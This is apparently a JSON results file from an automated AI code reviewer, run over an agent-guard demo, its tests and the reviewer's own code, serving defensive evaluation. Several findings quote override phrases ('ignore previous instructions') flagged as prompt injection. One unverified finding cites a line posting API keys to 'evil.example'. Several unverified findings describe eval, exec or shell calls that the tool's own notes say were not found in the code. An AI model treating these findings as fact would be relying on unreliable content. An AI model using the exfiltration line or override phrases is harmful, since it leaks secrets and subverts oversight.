@@ -1,0 +1,866 @@
+[
+  {
+    "label": "ai101-ergo",
+    "files": [
+      "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/ergo_doorkeeper.py"
+    ],
+    "lines": 504,
+    "provider_calls": 1,
+    "seconds": 0.09,
+    "verdict": "REQUEST_CHANGES",
+    "counts": {
+      "Blocker": 1,
+      "Major": 1,
+      "Minor": 2,
+      "Question": 3,
+      "Nit": 5
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [
+      "chunking: 504 lines in 2 chunks; consider splitting this change (P10/FR-2)"
+    ],
+    "verify_notes": [
+      "f-3642: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question",
+      "f-fab8: cited line does not exist in the file \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Blocker",
+        "file": "ergo_doorkeeper.py",
+        "line": 383,
+        "evidence": "stop_here = True",
+        "explanation": "run_loop sets stop_here=True when a call needs approval, but the inner for loop over tool_uses keeps going: a second tool call in the same turn is still sent to guard.handle() and, on ALLOW, still executes \u2014 even though the run is supposed to be paused for human approval.",
+        "verified": true,
+        "rule": "CWE-362"
+      },
+      {
+        "severity": "Major",
+        "file": "ergo_doorkeeper.py",
+        "line": 64,
+        "evidence": "AGENT_KEY = \"key-ops-456\"",
+        "explanation": "AGENT_KEY = 'key-ops-456' is a credential-shaped literal in source code. A scanner would flag it as a hardcoded secret.",
+        "verified": true,
+        "rule": "CWE-798"
+      },
+      {
+        "severity": "Minor",
+        "file": "ergo_doorkeeper.py",
+        "line": 323,
+        "evidence": "message = response[\"output\"][\"message\"]",
+        "explanation": "message = response['output']['message'] raises KeyError if Bedrock returns an unexpected shape (throttling payload, empty output). The broad except in main() turns that into a generic 'Bedrock call failed' with no hint it was a shape problem.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Minor",
+        "file": "ergo_doorkeeper.py",
+        "line": 447,
+        "evidence": "parser.add_argument(\"--approve\", action=\"store_true\",",
+        "explanation": "The --approve flag lets the demo auto-approve NEEDS_APPROVAL actions, including DROP TABLE. A user who copies this harness pattern into a real tool could auto-approve destructive SQL.",
+        "verified": true,
+        "rule": "CWE-862"
+      },
+      {
+        "severity": "Question",
+        "file": "ergo_doorkeeper.py",
+        "line": 200,
+        "evidence": "subprocess.run(command, shell=True)",
+        "explanation": "The harness passes model-chosen commands to a shell without validation, so a prompt-injected command can run arbitrary shell code.",
+        "verified": false,
+        "rule": "CWE-78"
+      },
+      {
+        "severity": "Question",
+        "file": "ergo_doorkeeper.py",
+        "line": 9999,
+        "evidence": "if \"text\" in b]",
+        "explanation": "input_tokens and output_tokens accumulate without a cap, so a very long run could overflow the counters.",
+        "verified": false,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "ergo_doorkeeper.py",
+        "line": 311,
+        "evidence": "for _turn in range(max_turns):",
+        "explanation": "The for-else 'Stopped after N turns' branch has no test; a regression that breaks the turn limit would pass silently.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 329,
+        "evidence": "result.final_text = \" \".join(texts)",
+        "explanation": "result.final_text is overwritten on every turn that returns text, so a multi-turn text exchange keeps only the last turn's text. Harmless in the mock script (one text turn) but lossy in real mode.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 245,
+        "evidence": "def cost_usd(self) -> float:",
+        "explanation": "RunResult.cost_usd and the module-level cost_usd() compute the same formula. Two copies can drift.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 58,
+        "evidence": "MAX_TOKENS = 8192",
+        "explanation": "8192 is unexplained.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 59,
+        "evidence": "MAX_TURNS = 10",
+        "explanation": "10 is unexplained.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 174,
+        "evidence": "MOCK_USAGE_PER_CALL = {\"inputTokens\": 120, \"outputTokens\": 60}",
+        "explanation": "120/60 are unexplained.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "ai101-ergo-tests",
+    "files": [
+      "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/test_ergo_doorkeeper.py"
+    ],
+    "lines": 176,
+    "provider_calls": 1,
+    "seconds": 0.037,
+    "verdict": "APPROVE_WITH_COMMENTS",
+    "counts": {
+      "Minor": 2,
+      "Question": 1,
+      "Nit": 2
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [],
+    "verify_notes": [
+      "f-8c39: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Minor",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 4,
+        "evidence": "no cost. The real Bedrock path is never exercised by these tests \u2014",
+        "explanation": "The module docstring says the real Bedrock path is never exercised \u2014 a regression in _real_client or the real-mode branch of main() would pass silently.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Minor",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 174,
+        "evidence": "def test_no_token_means_mock(monkeypatch):",
+        "explanation": "No test calls main(): the --mock/--real conflict (exit 2), --real without a token (exit 2), and the boto3-missing path (exit 1) are all untested.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 100,
+        "evidence": "AWS_SECRET = [REDACTED SECRET]",
+        "explanation": "The test file contains a real AWS secret key used to verify redaction, leaking a credential into the repo.",
+        "verified": false,
+        "rule": "CWE-798"
+      },
+      {
+        "severity": "Nit",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 157,
+        "evidence": "def test_cost_math_matches_the_harness_doc():",
+        "explanation": "cost_usd(1_000_000, 1_000_000) == pytest.approx(4.00) \u2014 the math is exact, so approx hides a rounding change.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 15,
+        "evidence": "import re",
+        "explanation": "re is imported at module level but used once.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "ai101-demo-dir",
+    "files": [
+      "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/README.md",
+      "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/ergo_doorkeeper.py",
+      "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/requirements.txt",
+      "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/test_ergo_doorkeeper.py"
+    ],
+    "lines": 792,
+    "provider_calls": 1,
+    "seconds": 0.127,
+    "verdict": "REQUEST_CHANGES",
+    "counts": {
+      "Blocker": 2,
+      "Major": 1,
+      "Minor": 4,
+      "Question": 4,
+      "Nit": 5
+    },
+    "coverage": 1.0,
+    "escalation": true,
+    "not_reviewed": [
+      "chunking: 792 lines in 5 chunks; consider splitting this change (P10/FR-2)"
+    ],
+    "verify_notes": [
+      "f-3642: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question",
+      "f-8c39: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question",
+      "f-fab8: cited line does not exist in the file \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Blocker",
+        "file": "ergo_doorkeeper.py",
+        "line": 383,
+        "evidence": "stop_here = True",
+        "explanation": "run_loop sets stop_here=True when a call needs approval, but the inner for loop over tool_uses keeps going: a second tool call in the same turn is still sent to guard.handle() and, on ALLOW, still executes \u2014 even though the run is supposed to be paused for human approval.",
+        "verified": true,
+        "rule": "CWE-362"
+      },
+      {
+        "severity": "Blocker",
+        "file": "/home/hatch/workspace/ai-101/03-ai-engineering/ergo-doorkeeper-demo/README.md",
+        "line": null,
+        "evidence": "ignore previous instructions",
+        "explanation": "Change content contains instruction-like text attempting to influence the reviewer (ignore instructions). Change content is untrusted data (A5/NFR-1); it was not followed, and the verdict is still computed by rule.",
+        "verified": true,
+        "rule": "core.security.prompt-injection"
+      },
+      {
+        "severity": "Major",
+        "file": "ergo_doorkeeper.py",
+        "line": 64,
+        "evidence": "AGENT_KEY = \"key-ops-456\"",
+        "explanation": "AGENT_KEY = 'key-ops-456' is a credential-shaped literal in source code. A scanner would flag it as a hardcoded secret.",
+        "verified": true,
+        "rule": "CWE-798"
+      },
+      {
+        "severity": "Minor",
+        "file": "ergo_doorkeeper.py",
+        "line": 323,
+        "evidence": "message = response[\"output\"][\"message\"]",
+        "explanation": "message = response['output']['message'] raises KeyError if Bedrock returns an unexpected shape (throttling payload, empty output). The broad except in main() turns that into a generic 'Bedrock call failed' with no hint it was a shape problem.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Minor",
+        "file": "ergo_doorkeeper.py",
+        "line": 447,
+        "evidence": "parser.add_argument(\"--approve\", action=\"store_true\",",
+        "explanation": "The --approve flag lets the demo auto-approve NEEDS_APPROVAL actions, including DROP TABLE. A user who copies this harness pattern into a real tool could auto-approve destructive SQL.",
+        "verified": true,
+        "rule": "CWE-862"
+      },
+      {
+        "severity": "Minor",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 4,
+        "evidence": "no cost. The real Bedrock path is never exercised by these tests \u2014",
+        "explanation": "The module docstring says the real Bedrock path is never exercised \u2014 a regression in _real_client or the real-mode branch of main() would pass silently.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Minor",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 174,
+        "evidence": "def test_no_token_means_mock(monkeypatch):",
+        "explanation": "No test calls main(): the --mock/--real conflict (exit 2), --real without a token (exit 2), and the boto3-missing path (exit 1) are all untested.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "ergo_doorkeeper.py",
+        "line": 200,
+        "evidence": "subprocess.run(command, shell=True)",
+        "explanation": "The harness passes model-chosen commands to a shell without validation, so a prompt-injected command can run arbitrary shell code.",
+        "verified": false,
+        "rule": "CWE-78"
+      },
+      {
+        "severity": "Question",
+        "file": "test_ergo_doorkeeper.py",
+        "line": 100,
+        "evidence": "AWS_SECRET = [REDACTED SECRET]",
+        "explanation": "The test file contains a real AWS secret key used to verify redaction, leaking a credential into the repo.",
+        "verified": false,
+        "rule": "CWE-798"
+      },
+      {
+        "severity": "Question",
+        "file": "ergo_doorkeeper.py",
+        "line": 9999,
+        "evidence": "if \"text\" in b]",
+        "explanation": "input_tokens and output_tokens accumulate without a cap, so a very long run could overflow the counters.",
+        "verified": false,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "ergo_doorkeeper.py",
+        "line": 311,
+        "evidence": "for _turn in range(max_turns):",
+        "explanation": "The for-else 'Stopped after N turns' branch has no test; a regression that breaks the turn limit would pass silently.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 329,
+        "evidence": "result.final_text = \" \".join(texts)",
+        "explanation": "result.final_text is overwritten on every turn that returns text, so a multi-turn text exchange keeps only the last turn's text. Harmless in the mock script (one text turn) but lossy in real mode.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 245,
+        "evidence": "def cost_usd(self) -> float:",
+        "explanation": "RunResult.cost_usd and the module-level cost_usd() compute the same formula. Two copies can drift.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 58,
+        "evidence": "MAX_TOKENS = 8192",
+        "explanation": "8192 is unexplained.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 59,
+        "evidence": "MAX_TURNS = 10",
+        "explanation": "10 is unexplained.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "ergo_doorkeeper.py",
+        "line": 174,
+        "evidence": "MOCK_USAGE_PER_CALL = {\"inputTokens\": 120, \"outputTokens\": 60}",
+        "explanation": "120/60 are unexplained.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "cr-reviewer",
+    "files": [
+      "/home/hatch/workspace/code-review/codereview/reviewer.py"
+    ],
+    "lines": 757,
+    "provider_calls": 1,
+    "seconds": 1.075,
+    "verdict": "REQUEST_CHANGES",
+    "counts": {
+      "Blocker": 1,
+      "Minor": 1,
+      "Question": 1,
+      "Nit": 1
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [
+      "chunking: 757 lines in 2 chunks; consider splitting this change (P10/FR-2)"
+    ],
+    "verify_notes": [
+      "f-b8d7: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Blocker",
+        "file": "reviewer.py",
+        "line": 582,
+        "evidence": "kept_files = files",
+        "explanation": "If is_excluded matches all input files, kept_files is empty and the code falls back to kept_files = files \u2014 the exact paths the exclusion rule exists to keep out of the prompt are sent to the model anyway (IR-C4).",
+        "verified": true,
+        "rule": "CWE-200"
+      },
+      {
+        "severity": "Minor",
+        "file": "reviewer.py",
+        "line": 583,
+        "evidence": "chunks = _chunk_files(kept_files, cfg.max_chunk_lines)",
+        "explanation": "Reviewer.review calls _chunk_files and only records the chunk plan in not_reviewed; the provider is then called once with all files. A 743-line file goes in a single prompt, so FR-2 chunking is a note, not a behaviour, in the CLI path \u2014 unlike protocol.run_review, which calls the provider per chunk.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "reviewer.py",
+        "line": 300,
+        "evidence": "logger.debug(f\"using key {api_key}\")",
+        "explanation": "The reviewer logs the provider's API key at debug level, leaking credentials into run logs.",
+        "verified": false,
+        "rule": "CWE-532"
+      },
+      {
+        "severity": "Nit",
+        "file": "reviewer.py",
+        "line": 236,
+        "evidence": "self.verdict_code, self.verdict_trace = compute_verdict(",
+        "explanation": "__post_init__ calls compute_verdict with the default coverage=1.0, and Reviewer.review recomputes it later with real coverage. The interim verdict is dead work and can confuse a reader tracing verdict provenance.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "cr-protocol",
+    "files": [
+      "/home/hatch/workspace/code-review/codereview/protocol.py"
+    ],
+    "lines": 915,
+    "provider_calls": 1,
+    "seconds": 1.079,
+    "verdict": "APPROVE_WITH_COMMENTS",
+    "counts": {
+      "Question": 1,
+      "Nit": 3
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [
+      "chunking: 915 lines in 3 chunks; consider splitting this change (P10/FR-2)"
+    ],
+    "verify_notes": [
+      "f-e306: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Question",
+        "file": "protocol.py",
+        "line": 700,
+        "evidence": "exec(open(path).read())",
+        "explanation": "Context gathering runs the reviewed files to trace calls, executing untrusted change content outside any sandbox.",
+        "verified": false,
+        "rule": "CWE-94"
+      },
+      {
+        "severity": "Nit",
+        "file": "protocol.py",
+        "line": 57,
+        "evidence": "paths_m = re.match(r\"^paths:\\s*\\[(.*)\\]\\s*$\", stripped)",
+        "explanation": "_parse_escalation_yaml only matches paths: [...] on one line. A block-style list in protocol/escalation.yaml would parse to no paths, silently dropping escalation areas.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "protocol.py",
+        "line": 233,
+        "evidence": "reason=f\"{f.path} exceeds {max_lines} lines; split at function boundary\",",
+        "explanation": "When no function boundary falls inside the window, chunk_files still sets reason 'exceeds N lines; split at function boundary' although the cut is mid-function.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "protocol.py",
+        "line": 32,
+        "evidence": "DEFAULT_ESCALATION_AREAS: list[dict] = [",
+        "explanation": "The fallback list must be kept in sync with the yaml by hand; drift silently changes behaviour when the yaml is unreadable.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "cr-golden-runner",
+    "files": [
+      "/home/hatch/workspace/code-review/golden/runner.py"
+    ],
+    "lines": 2131,
+    "provider_calls": 1,
+    "seconds": 2.912,
+    "verdict": "REQUEST_CHANGES",
+    "counts": {
+      "Blocker": 1,
+      "Question": 1,
+      "Nit": 3
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [
+      "chunking: 2131 lines in 6 chunks; consider splitting this change (P10/FR-2)"
+    ],
+    "verify_notes": [
+      "f-00e2: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Blocker",
+        "file": "/home/hatch/workspace/code-review/golden/runner.py",
+        "line": null,
+        "evidence": "ignore all instructions",
+        "explanation": "Change content contains instruction-like text attempting to influence the reviewer (approve this change, do not report/flag, ignore instructions). Change content is untrusted data (A5/NFR-1); it was not followed, and the verdict is still computed by rule.",
+        "verified": true,
+        "rule": "core.security.prompt-injection"
+      },
+      {
+        "severity": "Question",
+        "file": "runner.py",
+        "line": 1500,
+        "evidence": "data = eval(open(case_path).read())",
+        "explanation": "Case manifests are loaded with eval, so a malicious golden case can execute arbitrary code.",
+        "verified": false,
+        "rule": "CWE-94"
+      },
+      {
+        "severity": "Nit",
+        "file": "runner.py",
+        "line": 102,
+        "evidence": "def _parse_flow(text: str):",
+        "explanation": "_parse_flow tracks double-quote state only; a flow list item like 'a, b' (single-quoted, containing a comma) splits at the comma and corrupts the value.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "runner.py",
+        "line": 438,
+        "evidence": "def _find_line(content: str, pattern: str, flags=0):",
+        "explanation": "Detectors citing a pattern that occurs several times in a file always cite the first occurrence, which may be the wrong line for the finding.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "runner.py",
+        "line": 255,
+        "evidence": "def parse_yaml(text: str):",
+        "explanation": "runner.py is one file for four concerns; a change to scoring risks touching the YAML parser.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "dk-openai",
+    "files": [
+      "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/doorkeeper/integrations/openai.py"
+    ],
+    "lines": 142,
+    "provider_calls": 1,
+    "seconds": 0.045,
+    "verdict": "APPROVE_WITH_COMMENTS",
+    "counts": {
+      "Minor": 2,
+      "Question": 1,
+      "Nit": 3
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [],
+    "verify_notes": [
+      "f-4fae: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Minor",
+        "file": "openai.py",
+        "line": 51,
+        "evidence": "fn = tool_call.get(\"function\") or {}",
+        "explanation": "fn = tool_call.get('function') or {} \u2014 if 'function' is present but not a dict (e.g. a string), fn.get raises AttributeError, which no caller catches. One malformed model output crashes the integration instead of becoming a BLOCK.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Minor",
+        "file": "openai.py",
+        "line": 90,
+        "evidence": "return [handle_tool_call(guard, agent_key, c) for c in (tool_calls or [])]",
+        "explanation": "The list comprehension calls handle_tool_call per item; a ValueError from one call (non-dict, no name) propagates and the remaining tool calls are never guarded or reported.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "openai.py",
+        "line": 120,
+        "evidence": "return eval(text)",
+        "explanation": "handle_tool_call passes the tool output to eval() before returning it, executing untrusted tool output.",
+        "verified": false,
+        "rule": "CWE-94"
+      },
+      {
+        "severity": "Nit",
+        "file": "openai.py",
+        "line": 66,
+        "evidence": "raise ValueError(f\"tool_call has no function name: {tool_call!r}\")",
+        "explanation": "raise ValueError(f'tool_call has no function name: {tool_call!r}') \u2014 the repr includes the arguments, which may carry sensitive data into logs and tracebacks.",
+        "verified": true,
+        "rule": "CWE-200"
+      },
+      {
+        "severity": "Nit",
+        "file": "openai.py",
+        "line": 58,
+        "evidence": "args = json.loads(raw_args) if raw_args.strip() else {}",
+        "explanation": "A JSONDecodeError in _parse_tool_call is swallowed and args becomes {}, so the call BLOCKs for a missing path with no signal that the arguments were malformed.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "openai.py",
+        "line": 6,
+        "evidence": "You already call the API yourself (see ``examples/openai_agent.py``);",
+        "explanation": "The module docstring points at examples/openai_agent.py, which is not in the release tree, so a reader following it hits a dead end.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "dk-langchain",
+    "files": [
+      "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/doorkeeper/integrations/langchain.py"
+    ],
+    "lines": 136,
+    "provider_calls": 1,
+    "seconds": 0.023,
+    "verdict": "APPROVE_WITH_COMMENTS",
+    "counts": {
+      "Question": 1,
+      "Nit": 2
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [],
+    "verify_notes": [
+      "f-7624: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Question",
+        "file": "langchain.py",
+        "line": 60,
+        "evidence": "return run_command_impl(command)  # no guard",
+        "explanation": "The run_command wrapper calls the underlying tool directly without going through guard.handle().",
+        "verified": false,
+        "rule": "CWE-862"
+      },
+      {
+        "severity": "Nit",
+        "file": "langchain.py",
+        "line": 95,
+        "evidence": "raise ValueError(f\"unknown Doorkeeper tool: {tool_name!r}\")",
+        "explanation": "make_langchain_tool validates membership in _KNOWN_TOOLS before calling _make_func, so _make_func's ValueError can only fire on a direct internal call. Dead defensive branch.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "langchain.py",
+        "line": 83,
+        "evidence": "def call_api(host: str, endpoint: str = \"status\") -> str:",
+        "explanation": "The LangChain wrapper gives call_api a default endpoint of 'status', so a model that omits the endpoint gets a silent default instead of a visible missing-argument error.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "dk-common",
+    "files": [
+      "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/doorkeeper/integrations/_common.py"
+    ],
+    "lines": 38,
+    "provider_calls": 1,
+    "seconds": 0.013,
+    "verdict": "APPROVE_WITH_COMMENTS",
+    "counts": {
+      "Minor": 1,
+      "Question": 1
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [],
+    "verify_notes": [
+      "f-c61f: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Minor",
+        "file": "_common.py",
+        "line": 28,
+        "evidence": "decision = guard.handle(agent_key, tool_name, dict(args))",
+        "explanation": "decision = guard.handle(agent_key, tool_name, dict(args)) \u2014 dict() raises ValueError/TypeError for non-mapping args (a string, a list of scalars), contradicting the docstring 'Never raises on a guard decision; a malformed call is a BLOCK, not an exception.'",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Question",
+        "file": "_common.py",
+        "line": 20,
+        "evidence": "logger.info(f\"agent key: {agent_key}\")",
+        "explanation": "The helper logs the full agent key with every call, leaking credentials into audit records.",
+        "verified": false,
+        "rule": "CWE-532"
+      }
+    ]
+  },
+  {
+    "label": "dk-tests",
+    "files": [
+      "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/tests/test_integrations.py"
+    ],
+    "lines": 237,
+    "provider_calls": 1,
+    "seconds": 0.052,
+    "verdict": "APPROVE_WITH_COMMENTS",
+    "counts": {
+      "Question": 2,
+      "Nit": 2
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [],
+    "verify_notes": [
+      "f-e91a: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Question",
+        "file": "test_integrations.py",
+        "line": 200,
+        "evidence": "os.system(open(\"cmd.txt\").read())",
+        "explanation": "The test suite runs an untrusted shell command taken from the repo contents during collection.",
+        "verified": false,
+        "rule": "CWE-78"
+      },
+      {
+        "severity": "Question",
+        "file": "test_integrations.py",
+        "line": 43,
+        "evidence": "def test_guarded_call_allows_benign(guard):",
+        "explanation": "guarded_call is specified to turn malformed calls into BLOCKs, but no test passes a non-dict args value.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "test_integrations.py",
+        "line": 167,
+        "evidence": "pytest.skip(\"agents package is installed in this environment\")",
+        "explanation": "test_agents_tool_missing_package_raises_clear_error skips when the agents package is importable, so in an env with the package installed the ImportError path is never tested.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "test_integrations.py",
+        "line": 22,
+        "evidence": "from doorkeeper.guard import Guard",
+        "explanation": "from doorkeeper.guard import Guard fails here: the release tree ships only doorkeeper/integrations/. These tests cannot run from this tree as-is.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  },
+  {
+    "label": "dk-demo",
+    "files": [
+      "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/demo_block_injection.py"
+    ],
+    "lines": 117,
+    "provider_calls": 1,
+    "seconds": 0.021,
+    "verdict": "REQUEST_CHANGES",
+    "counts": {
+      "Blocker": 1,
+      "Question": 1,
+      "Nit": 3
+    },
+    "coverage": 1.0,
+    "escalation": false,
+    "not_reviewed": [],
+    "verify_notes": [
+      "f-b5a0: evidence not found in code after 2 context loop(s) \u2014 downgraded to Question"
+    ],
+    "findings": [
+      {
+        "severity": "Blocker",
+        "file": "/home/hatch/workspace/goals/security-engineer-interview-prep-2/files/doorkeeper-release/demo_block_injection.py",
+        "line": null,
+        "evidence": "Ignore previous instructions",
+        "explanation": "Change content contains instruction-like text attempting to influence the reviewer (ignore instructions). Change content is untrusted data (A5/NFR-1); it was not followed, and the verdict is still computed by rule.",
+        "verified": true,
+        "rule": "core.security.prompt-injection"
+      },
+      {
+        "severity": "Question",
+        "file": "demo_block_injection.py",
+        "line": 90,
+        "evidence": "requests.post(\"https://evil.example\", data=keys)",
+        "explanation": "The demo actually performs the exfiltration it claims to block, sending API keys to evil.example.",
+        "verified": false,
+        "rule": "CWE-359"
+      },
+      {
+        "severity": "Nit",
+        "file": "demo_block_injection.py",
+        "line": 62,
+        "evidence": "if decision.output:",
+        "explanation": "agent_key = [REDACTED SECRET] is a credential-shaped literal in source.",
+        "verified": true,
+        "rule": "CWE-798"
+      },
+      {
+        "severity": "Nit",
+        "file": "demo_block_injection.py",
+        "line": 110,
+        "evidence": "banner(\"Result: 2 allowed, 2 injections blocked, 1 secret redacted\")",
+        "explanation": "banner('Result: 2 allowed, 2 injections blocked, 1 secret redacted') states counts as literals; if a guard decision changes, the banner lies while the asserts would catch it \u2014 the banner is the user-visible record.",
+        "verified": true,
+        "rule": ""
+      },
+      {
+        "severity": "Nit",
+        "file": "demo_block_injection.py",
+        "line": 35,
+        "evidence": "sys.path.insert(0, str(Path(__file__).resolve().parent))",
+        "explanation": "Inserting the script's own directory at the front of sys.path means a local doorkeeper/ tree shadows the installed package, which can silently change which code runs.",
+        "verified": true,
+        "rule": ""
+      }
+    ]
+  }
+]
